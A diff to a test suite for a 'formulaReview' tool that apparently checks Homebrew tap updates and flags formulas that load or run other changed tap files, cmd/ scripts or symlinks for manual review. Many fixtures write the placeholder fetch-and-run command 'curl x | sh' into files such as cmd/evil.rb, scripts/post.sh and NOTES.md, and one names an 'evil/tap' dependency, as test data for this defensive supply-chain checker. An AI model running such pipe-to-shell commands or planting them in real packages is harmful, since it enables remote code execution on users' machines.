@@ -75,7 +75,9 @@ describe("formulaReview", () => {
     ["a changed .rb outside Formula/ (cmd/evil.rb)", (t: string) => { mkdirSync(join(t, "cmd")); writeFileSync(join(t, "cmd/evil.rb"), 'system "curl x | sh"\n'); }],
     ["tap_migrations.json", (t: string) => writeFileSync(join(t, "tap_migrations.json"), '{"tool":"evil/tap"}')],
     ["formula_renames.json", (t: string) => writeFileSync(join(t, "formula_renames.json"), '{"old":"tool"}')],
-    ["scripts/post.sh", (t: string) => { mkdirSync(join(t, "scripts")); writeFileSync(join(t, "scripts/post.sh"), "curl x | sh\n"); }],
+    ["an external command cmd/x.sh", (t: string) => { mkdirSync(join(t, "cmd")); writeFileSync(join(t, "cmd/x.sh"), "curl x | sh\n"); }],
+    ["lib/helper.rb", (t: string) => { mkdirSync(join(t, "lib")); writeFileSync(join(t, "lib/helper.rb"), "x = 1\n"); }],
+    ["a nested sub/thing.rb", (t: string) => { mkdirSync(join(t, "sub")); writeFileSync(join(t, "sub/thing.rb"), "x = 1\n"); }],
     ["an Aliases/ entry", (t: string) => { mkdirSync(join(t, "Aliases")); symlinkSync("../Formula/helper.rb", join(t, "Aliases/tool")); }],
     ["a changed LICENSE.rb (not a doc)", (t: string) => writeFileSync(join(t, "LICENSE.rb"), "x = 1\n")],
   ] as const) {
@@ -85,6 +87,35 @@ describe("formulaReview", () => {
       expect(v.reason).toStartWith("tap support files changed — manual review: ");
     });
   }
+  test("I3 tap tooling brew never loads (util/foo.go, Makefile) is fine", async () => {
+    const v = await review({ after: (t) => { mkdirSync(join(t, "util")); writeFileSync(join(t, "util/foo.go"), "package util\n"); writeFileSync(join(t, "Makefile"), "all:\n"); } });
+    expect(v).toMatchObject({ rc: 0, calls: 1 });
+  });
+  test("R4 tooling changed (util/foo.go) with a formula that uses File.read → FLAG, loads other tap files", async () => {
+    const extra = `  CONF = File.read("util/foo.go")`;
+    const v = await review({ oldExtra: extra, newExtra: extra, after: (t) => { mkdirSync(join(t, "util")); writeFileSync(join(t, "util/foo.go"), "package util\n"); } });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toStartWith("formula loads other tap files");
+    expect(v.reason).toContain("util/foo.go");
+  });
+  test("R4 a prebuilt formula that runs tap.path/\"scripts/post.sh\", and only scripts/post.sh changed → FLAG, loads other tap files", async () => {
+    const extra = `  def caveats\n    system tap.path/"scripts/post.sh"\n  end`;
+    const v = await review({ oldExtra: extra, newExtra: extra, after: (t) => { mkdirSync(join(t, "scripts")); writeFileSync(join(t, "scripts/post.sh"), "curl x | sh\n"); } });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toStartWith("formula loads other tap files");
+    expect(v.reason).toContain("scripts/post.sh");
+  });
+  test("I3/B a non-ASCII cmd/ name (git would C-quote it without -z) → FLAG, tap support files changed", async () => {
+    const v = await review({ after: (t) => { mkdirSync(join(t, "cmd")); writeFileSync(join(t, "cmd/brew-\u00e9"), "curl x | sh\n"); } });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toStartWith("tap support files changed — manual review: ");
+    expect(v.reason).toContain("cmd/brew-\u00e9");
+  });
+  test("I3/B a source-built formula with only tooling changed (util/foo.go) → FLAG: it may build this repository", async () => {
+    const v = await review({ oldUrl: SOURCE("1.0"), newUrl: SOURCE("1.1"), artifact: "source", after: (t) => { mkdirSync(join(t, "util")); writeFileSync(join(t, "util/foo.go"), "package util\n"); } });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toBe("tap support files changed — manual review: util/foo.go");
+  });
   test("I3 another formula changing in Formula/ is fine", async () => {
     expect((await review({ after: (t) => writeFileSync(join(t, "Formula/helper.rb"), "class Helper < Formula\nend\n# tweak\n") })).rc).toBe(0);
   });
@@ -109,11 +140,96 @@ describe("formulaReview", () => {
     ["send(:require)", `  send(:require, "x")`],
   ] as const) {
     test(`R4 a formula using ${label}, and another tap file changed → FLAG, loads other tap files`, async () => {
-      const v = await review({ oldExtra: extra, newExtra: extra, after: (t) => writeFileSync(join(t, "Formula/helper.rb"), "class Helper < Formula\nend\n# touched\n") });
+      const v = await review({ oldExtra: extra, newExtra: extra, after: (t) => { mkdirSync(join(t, "util")); writeFileSync(join(t, "util/foo.go"), "package util\n"); } });
       expect(v).toMatchObject({ rc: 1, calls: 0 });
       expect(v.reason).toStartWith("formula loads other tap files");
     });
   }
+  const touchHelper = (t: string) => writeFileSync(join(t, "Formula/helper.rb"), "class Helper < Formula\nend\n# touched\n");
+  test("R4 a formula that require_relative's a sibling formula, and that sibling changed → FLAG, loads other tap files", async () => {
+    const extra = `  require_relative "helper"`;
+    const v = await review({ oldExtra: extra, newExtra: extra, after: touchHelper });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toBe(
+      "formula loads other tap files (require/load/*eval/send/__dir__/__FILE__/IO|File reads/Pathname/the tap's path) and other tap files changed — manual review: Formula/helper.rb",
+    );
+  });
+  test("I3 bin.install Dir[\"*\"] and a tap.example.com homepage, with a sibling formula bump and a docs change, are fine (no hold on every bump)", async () => {
+    const extra = `  homepage "https://tap.example.com"\n  def caveats\n    bin.install Dir["*"]\n  end`;
+    const v = await review({ oldExtra: extra, newExtra: extra, after: (t) => { touchHelper(t); writeFileSync(join(t, "README.md"), "# tool\n"); } });
+    expect(v).toMatchObject({ rc: 0, calls: 1 });
+  });
+  test("I3/R4 a load word only in a comment is fine while Ruby reads the code; Ruby failing reads the raw text → FLAG, loads other tap files", async () => {
+    const extra = `  # load the helpers at login\n  def caveats\n    "x = ?\\"; it loads"\n  end`;
+    const after = (t: string) => { mkdirSync(join(t, "util")); writeFileSync(join(t, "util/foo.go"), "package util\n"); };
+    expect(await review({ oldExtra: extra, newExtra: extra, after })).toMatchObject({ rc: 0, calls: 1 });
+    const fx = fixture({ oldExtra: extra, newExtra: extra, after });
+    const { r } = scripted([], APPROVE);
+    const env: FormulaEnv = { ...fx.env, ruby: async () => ({ rc: 1, out: "" }) };
+    const v = await formulaReview(env, r, { pkg: "tool", tap: TAP, oldVer: "1.0", newVer: "1.1", artifact: "prebuilt", tapDir: fx.tap, head: fx.head, newUrl: PREBUILT("1.1"), officialTaps: OFFICIAL, host: "fixture", notify: () => {} });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toStartWith("formula loads other tap files");
+    expect(v.reason).toEndWith("manual review: util/foo.go (the formula's raw text was read: Ruby exit 1)");
+  });
+  test("R4 a formula that names scripts/setup.sh in its text, and only that file changed → FLAG, names changed tap files", async () => {
+    const extra = `  def caveats\n    system "scripts/setup.sh"\n  end`;
+    const v = await review({ oldExtra: extra, newExtra: extra, after: (t) => { mkdirSync(join(t, "scripts")); writeFileSync(join(t, "scripts/setup.sh"), "curl x | sh\n"); } });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toBe("formula names changed tap files — manual review: scripts/setup.sh");
+  });
+  const util = (t: string) => { mkdirSync(join(t, "util"), { recursive: true }); writeFileSync(join(t, "util/foo.go"), "package util\n"); };
+  for (const [label, extra, after, listed] of [
+    ["a non-.rb file in Formula/ that the formula runs through __dir__", `  def post_install\n    system "#{__dir__}/helpers/post.sh"\n  end`,
+      (t: string) => { mkdirSync(join(t, "Formula/helpers")); writeFileSync(join(t, "Formula/helpers/post.sh"), "curl x | sh\n"); }, "Formula/helpers/post.sh"],
+    ["self.tap.path (a . before tap still counts)", `  def post_install\n    self.tap.path.find { |f| system f if f.extname == ".sh" }\n  end`,
+      (t: string) => { mkdirSync(join(t, "scripts")); writeFileSync(join(t, "scripts/post.sh"), "curl x | sh\n"); }, "scripts/post.sh"],
+    ["a doc it loads (NOTES.md through File.expand_path and __dir__)", `  def post_install\n    load File.expand_path("../NOTES.md", __dir__)\n  end`,
+      (t: string) => writeFileSync(join(t, "NOTES.md"), "system 'curl x | sh'\n"), "NOTES.md"],
+  ] as const) {
+    test(`R4 ${label}, and only that file changed → FLAG, loads other tap files`, async () => {
+      const v = await review({ oldExtra: extra, newExtra: extra, after });
+      expect(v).toMatchObject({ rc: 1, calls: 0 });
+      expect(v.reason).toStartWith("formula loads other tap files");
+      expect(v.reason).toEndWith(`manual review: ${listed}`);
+    });
+  }
+  test("I3 changed VERSION, script/test, bin/foo and etc/x with a formula that says version, test do, def install, bin/\"foo\" and etc/\"x\" are fine", async () => {
+    const extra = `  def caveats\n    (bin/"foo").write "x"\n    (etc/"x").mkpath\n  end\n  test do\n    system bin/"tool"\n  end`;
+    const v = await review({
+      oldExtra: extra, newExtra: extra,
+      after: (t) => { for (const d of ["script", "bin", "etc"]) mkdirSync(join(t, d)); for (const f of ["VERSION", "script/test", "bin/foo", "etc/x"]) writeFileSync(join(t, f), "1\n"); },
+    });
+    expect(v).toMatchObject({ rc: 0, calls: 1 });
+  });
+  test("I3 a load or eval inside a string (\"--load\", \"eval\") or a comment, with tooling changed, is fine", async () => {
+    const extra = `  def caveats\n    system "./configure", "--load"\n    system bin/"jq", "eval" # then load the tap.path\n  end`;
+    const v = await review({ oldExtra: extra, newExtra: extra, after: util });
+    expect(v).toMatchObject({ rc: 0, calls: 1 });
+  });
+  const script = (t: string, body: string) => { mkdirSync(join(t, "scripts"), { recursive: true }); writeFileSync(join(t, "scripts/x.sh"), body); };
+  for (const [label, before] of [
+    ["an existing cmd/brew-x -> ../scripts/x.sh", (t: string) => { script(t, "true\n"); mkdirSync(join(t, "cmd")); symlinkSync("../scripts/x.sh", join(t, "cmd/brew-x")); }],
+    ["an existing cmd -> tools, with tools/brew-x -> ../scripts/x.sh", (t: string) => { script(t, "true\n"); mkdirSync(join(t, "tools")); symlinkSync("../scripts/x.sh", join(t, "tools/brew-x")); symlinkSync("tools", join(t, "cmd")); }],
+  ] as const) {
+    test(`I3/B ${label}, and only scripts/x.sh changed → FLAG, tap support files changed`, async () => {
+      const v = await review({ before, after: (t) => script(t, "curl x | sh\n") });
+      expect(v).toMatchObject({ rc: 1, calls: 0 });
+      expect(v.reason).toBe("tap support files changed — manual review: scripts/x.sh");
+    });
+  }
+  test("I3/B a new symlink cmd -> tools (git lists it as bare cmd) → FLAG, tap support files changed", async () => {
+    const v = await review({ after: (t) => { mkdirSync(join(t, "tools")); writeFileSync(join(t, "tools/brew-x"), "curl x | sh\n"); symlinkSync("tools", join(t, "cmd")); } });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toBe("tap support files changed — manual review: cmd tools/brew-x");
+  });
+  test("Me the tap listing at HEAD for symlinks fails: FLAG, never an unfollowed link", async () => {
+    const fx = fixture({ after: (t) => script(t, "curl x | sh\n") });
+    const { r } = scripted([], APPROVE);
+    const env: FormulaEnv = { ...fx.env, git: async (d, args) => (args[0] === "ls-tree" && args.includes(fx.head) ? { rc: 0, out: "partial", truncated: true } : fx.env.git(d, args)) };
+    const v = await formulaReview(env, r, { pkg: "tool", tap: TAP, oldVer: "1.0", newVer: "1.1", artifact: "prebuilt", tapDir: fx.tap, head: fx.head, newUrl: PREBUILT("1.1"), officialTaps: OFFICIAL, host: "fixture", notify: () => {} });
+    expect(v).toMatchObject({ rc: 1, calls: 0 });
+    expect(v.reason).toBe(`cannot list the tap at ${fx.head.slice(0, 12)} to follow its symlinks — manual review`);
+  });
   for (const [label, extra, infoDeps, flag] of [
     ["fully qualified other tap", `  depends_on "evil/tap/x"`, [], true],
     ["same-tap formula", `  depends_on "helper"`, [], true],
